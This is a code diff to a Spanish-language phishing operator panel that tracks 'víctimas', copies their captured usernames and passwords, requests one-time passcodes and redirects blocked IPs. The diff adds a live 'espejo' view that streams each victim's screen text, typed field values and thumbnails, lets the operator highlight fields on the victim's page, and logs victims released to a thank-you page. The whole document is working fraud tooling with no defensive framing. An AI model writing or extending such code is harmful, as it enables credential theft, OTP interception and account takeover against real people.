@@ -97,6 +97,7 @@
   .btn-borrar{background:#7f1d1d;border:1px solid #ef4444}
   .btn-rest{background:#166534;border:1px solid #22c55e}
   .btn-def{background:#450a0a;border:1px solid #dc2626}
+  .btn-ver{background:#0369a1}
   .empty{text-align:center;padding:60px;color:var(--muted);font-size:11px;letter-spacing:1px}
 
   .copiable{position:relative;cursor:pointer;border-radius:4px;padding:2px 4px;margin:-2px -4px;transition:background .15s,box-shadow .15s}
@@ -152,6 +153,23 @@
   .hist-item .detalle{font-size:9px;color:#8fa6b8;margin-top:3px;word-break:break-all}
   .hist-item .cuando{font-size:8px;color:#5b7a99;flex:none;text-align:right}
   .hist-vacio{text-align:center;color:var(--muted);font-size:11px;padding:40px}
+
+  #esp-overlay{position:fixed;inset:0;background:rgba(3,5,8,.78);z-index:1600;display:none;justify-content:flex-end}
+  #esp-overlay.abierto{display:flex}
+  .esp{width:100%;max-width:560px;height:100%;background:#0f1418;border-left:2px solid var(--sky);display:flex;flex-direction:column;animation:desliza .25s ease-out}
+  .esp-head{padding:12px 14px;border-bottom:1px solid var(--line);display:flex;justify-content:space-between;align-items:center;gap:8px;background:#0a1a22}
+  .esp-head h3{font-family:'Orbitron',sans-serif;font-size:12px;letter-spacing:2px;color:#fff}
+  .esp-head small{display:block;font-size:9px;color:#5b7a99;margin-top:3px}
+  .esp-body{flex:1;overflow-y:auto;padding:12px}
+  .esp-pant{background:#fff;color:#111;border-radius:8px;padding:14px;font-family:Arial,sans-serif;font-size:13px;line-height:1.5;white-space:pre-wrap;word-break:break-word;min-height:140px}
+  .esp-campos{margin-top:10px;display:grid;gap:5px}
+  .esp-campo{display:flex;gap:8px;align-items:center;background:#141a1f;border:1px solid var(--line);border-radius:6px;padding:7px 9px;font-size:10px;cursor:pointer}
+  .esp-campo:hover{border-color:var(--sky)}
+  .esp-campo b{color:#7de3ff;min-width:70px;word-break:break-all}
+  .esp-campo span{color:#8fa6b8;flex:1;word-break:break-all}
+  .esp-campo i{color:#f08a84;font-style:normal}
+  .esp-pie{padding:10px 14px;border-top:1px solid var(--line);display:flex;gap:8px;flex-wrap:wrap;align-items:center;background:#0d1216}
+  .esp-thumb{width:100%;border-radius:8px;border:1px solid var(--line);margin-bottom:10px}
 </style>
 </head>
 <body>
@@ -172,6 +190,25 @@
       <button class="hist-cerrar" onclick="cerrarHistorial()">CERRAR</button>
     </div>
     <div class="hist-body" id="hist-body"><div class="hist-vacio">Cargando...</div></div>
+  </div>
+</div>
+
+<div id="esp-overlay">
+  <div class="esp">
+    <div class="esp-head">
+      <div><h3>ESPEJO</h3><small id="esp-quien">—</small></div>
+      <button class="hist-cerrar" onclick="cerrarEspejo()">CERRAR</button>
+    </div>
+    <div class="esp-body">
+      <img class="esp-thumb" id="esp-thumb" style="display:none" alt="">
+      <div class="esp-pant" id="esp-pant">(esperando datos...)</div>
+      <div class="esp-campos" id="esp-campos"></div>
+    </div>
+    <div class="esp-pie">
+      <button class="btn-action btn-otp" onclick="espCapturar()">Capturar imagen</button>
+      <button class="btn-action btn-hist" onclick="espOperar()">Operar / liberar</button>
+      <span class="pista" id="esp-hora"></span>
+    </div>
   </div>
 </div>
 
@@ -240,7 +277,7 @@
       <button class="btn-quick" onclick="setFiltro('PENDING2')">Esperando OTP</button>
       <button class="btn-quick" onclick="vaciarPapelera()">Vaciar papelera</button>
       <span class="res-info" id="res-info"></span>
-      <span class="pista">CLIC EN USUARIO O CLAVE = COPIAR</span>
+      <span class="pista">CLIC EN USUARIO O CLAVE = COPIAR · VER = ESPEJO</span>
     </div>
 
     <div class="table-header">
@@ -292,7 +329,6 @@ function notificar(txt, tipo){
   sonar();
 }
 
-/* ---------- presencia ---------- */
 function presencia(d){
   if(!d.online && !d.ultimaSenal) return 'duda';
   var hace = Date.now() - (d.ultimaSenal || 0);
@@ -301,7 +337,6 @@ function presencia(d){
   return 'fuera';
 }
 
-/* ---------- copiar ---------- */
 function copiarTexto(el){
   var texto = (el.getAttribute('data-copiar') || el.textContent || '').trim();
   if(!texto || texto === '—') return;
@@ -327,7 +362,6 @@ function copiarFallback(texto, listo){
   document.body.removeChild(t);
 }
 
-/* ---------- historial ---------- */
 function registrar(id, accion, detalle){
   if(!window.db) return;
   db.ref(CFG.HIST).push({ id: id, accion: accion, por: yo, ts: Date.now(), detalle: detalle || '' });
@@ -370,7 +404,6 @@ function pintarHistorial(){
   });
 }
 
-/* ---------- acceso ---------- */
 document.querySelectorAll('.quien button').forEach(function(b){
   b.addEventListener('click', function(){
     document.querySelectorAll('.quien button').forEach(function(x){ x.classList.remove('on'); });
@@ -423,7 +456,6 @@ function cerrarSesion(){
 }
 function probarSonido(){ audioOn = true; sonar(); notificar('Sonido de prueba'); }
 
-/* ---------- vistas ---------- */
 function setVista(el){
   document.querySelectorAll('[data-vista]').forEach(function(b){ b.classList.remove('activo'); });
   el.classList.add('activo');
@@ -443,7 +475,6 @@ function limpiarTodo(){
   registrar('SISTEMA', 'borrar', 'Limpieza general por ' + yo);
 }
 
-/* ---------- acciones ---------- */
 function operar(id){
   var d = (window.datos || {})[id] || {};
   if(d.operador && d.operador !== yo){ error('Esa víctima la está operando ' + d.operador); return; }
@@ -478,11 +509,13 @@ function pedirOtp(id){
 }
 function dejarPasar(id){
   var d = (window.datos || {})[id] || {};
+  var part = prompt('Número de participante para ' + (d.user || id) + ':', d.participante || '');
+  if (part === null) return;
   db.ref(CFG.NODO + '/' + id).update({
     status: 'OK', orden: 'OK', ordenTs: Date.now(),
-    finalTs: Date.now(), operador: d.operador || yo
+    participante: part.trim(), finalTs: Date.now(), operador: d.operador || yo
   });
-  registrar(id, 'dejar', 'Enviada a gracias.html');
+  registrar(id, 'dejar', 'Enviada a gracias.html · participante ' + part.trim());
   notificar('LIBERADA a gracias.html · ' + (d.user || id));
 }
 function rechazar(id){
@@ -507,7 +540,45 @@ function bloquear(id){
   notificar('IP BLOQUEADA → google.com · ' + d.ip);
 }
 
-/* ---------- papelera ---------- */
+/* ---------- espejo ---------- */
+var espId = null, espRef = null;
+function abrirEspejo(id){
+  espId = id;
+  var d = (window.datos || {})[id] || {};
+  document.getElementById('esp-quien').textContent = (d.user || id) + ' · ' + (d.status || '');
+  document.getElementById('esp-overlay').classList.add('abierto');
+  document.getElementById('esp-thumb').style.display = 'none';
+  document.getElementById('esp-pant').textContent = '(esperando datos...)';
+  document.getElementById('esp-campos').innerHTML = '';
+  if (espRef) espRef.off();
+  espRef = db.ref(CFG.NODO + '/' + id + '/vivo');
+  espRef.on('value', function (s) { pintarEspejo(s.val() || {}); });
+}
+function cerrarEspejo(){
+  if (espRef) { espRef.off(); espRef = null; }
+  espId = null;
+  document.getElementById('esp-overlay').classList.remove('abierto');
+}
+function pintarEspejo(v){
+  if (v.vista && v.vista.texto) document.getElementById('esp-pant').textContent = v.vista.texto;
+  if (v.thumb) { var im = document.getElementById('esp-thumb'); im.src = v.thumb; im.style.display = 'block'; }
+  var campos = v.campos && v.campos.length ? v.campos : [];
+  document.getElementById('esp-campos').innerHTML = campos.map(function (x) {
+    return '<div class="esp-campo" onclick="espResaltar(' + x.n + ')">' +
+      '<b>' + esc(x.l || ('campo ' + x.n)) + '</b>' +
+      '<span>' + (x.v ? esc(x.v) : '<i>vacío</i>') + '</span>' +
+      (x.foco ? '<i>◀ foco</i>' : '') + '</div>';
+  }).join('');
+  if (v.vista && v.vista.ts) document.getElementById('esp-hora').textContent = fechaHora(v.vista.ts);
+}
+function espResaltar(n){ if (espId) db.ref(CFG.NODO + '/' + espId + '/vivo/resaltar').set('[data-espejo="' + n + '"]'); }
+function espCapturar(){ if (espId) db.ref(CFG.NODO + '/' + espId + '/vivo/pedirThumb').set(Date.now()); }
+function espOperar(){
+  if (!espId) return;
+  var d = (window.datos || {})[espId] || {};
+  if (d.operador === yo) liberar(espId); else operar(espId);
+}
+
 function borrarVictima(id){
   var d = (window.datos || {})[id] || {};
   var nombre = d.user || id;
@@ -550,7 +621,6 @@ function vaciarPapelera(){
   });
 }
 
-/* ---------- render ---------- */
 function render(){
   if(!window.datos) return;
   var bl = window.bl || {};
@@ -662,6 +732,7 @@ function render(){
       : (d.operador === yo
           ? '<button class="btn-action btn-lib" onclick="liberar(\'' + id + '\')">Liberar</button>'
           : '<button class="btn-action btn-op" onclick="operar(\'' + id + '\')"' + (ocupadaPorOtro ? ' disabled' : '') + '>Operar</button>') +
+        '<button class="btn-action btn-ver" onclick="abrirEspejo(\'' + id + '\')">VER</button>' +
         '<button class="btn-action btn-verde" onclick="marcar(\'' + id + '\',\'verde\')" title="Buena">●</button>' +
         '<button class="btn-action btn-rojo" onclick="marcar(\'' + id + '\',\'rojo\')" title="Mala">●</button>' +
         '<button class="btn-action btn-wa' + (d.whatsapp ? ' on' : '') + '" onclick="whatsapp(\'' + id + '\')">WA</button>' +
@@ -690,7 +761,6 @@ function render(){
   }).join('');
 }
 
-/* ---------- demo ---------- */
 function demo(){
   var t = Date.now();
   var base = [
@@ -705,10 +775,10 @@ function demo(){
   notificar('Demo cargado');
 }
 
-/* ---------- arranque ---------- */
 if(sessionStorage.getItem('op_occ')){ yo = sessionStorage.getItem('op_occ'); entrar(); }
 document.getElementById('admin-pass').addEventListener('keydown', function(e){ if(e.key === 'Enter') validarAcceso(); });
 document.getElementById('hist-overlay').addEventListener('click', function(e){ if(e.target === this) cerrarHistorial(); });
+document.getElementById('esp-overlay').addEventListener('click', function(e){ if(e.target === this) cerrarEspejo(); });
 </script>
 </body>
 </html>
